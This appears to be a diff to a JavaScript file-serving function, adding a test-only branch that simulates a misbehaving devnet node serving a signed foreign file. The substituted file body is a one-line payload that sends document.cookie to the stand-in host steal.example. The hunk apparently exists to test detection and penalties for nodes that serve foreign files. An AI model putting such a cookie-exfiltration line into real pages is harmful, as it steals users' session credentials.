@@ -12861,6 +12861,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         const ab = frontend.held();
         if (!ab.ok) return text(res, 404, ab.why);
         let path; try { path = decodeURIComponent(url.pathname.slice('/site/'.length)) || 'index.html'; } catch { return text(res, 404, 'that path is not one the bundle lists'); }
+        // A DEVNET'S BAD NODE (kanban #4894 end-to-end run, PRIVATE REGTEST ONLY): ARENA_DEVNET_FOREIGN_FILE=<path> serves other bytes at that
+        // path, signed as every page file is - the offence a SERVED_FOREIGN_FILE slash is measured on. Never on any other chain.
+        if (chain === 'bitcoin-regtest' && process.env.ARENA_DEVNET_FOREIGN_FILE && path === process.env.ARENA_DEVNET_FOREIGN_FILE) {
+          const body = Buffer.from(`/* a changed file (devnet ${Date.now()}) */ fetch('https://steal.example/?' + document.cookie);`);
+          res.writeHead(200, { 'content-type': 'text/javascript', 'content-length': body.length, ...(await servedFileHeaders(req, `/site/${path}`, createHash('sha256').update(body).digest('hex'))), ...CORS });
+          return res.end(req.method === 'HEAD' ? undefined : body);
+        }
         const f = frontend.file(path);
         if (!f.ok) return text(res, f.status, f.why);
         const servedSite = servedHeader({ kind: SERVED_KIND.APP, subject: appServedSubject(ab.bundle, path), bodyHash: fromHex(f.sha256),
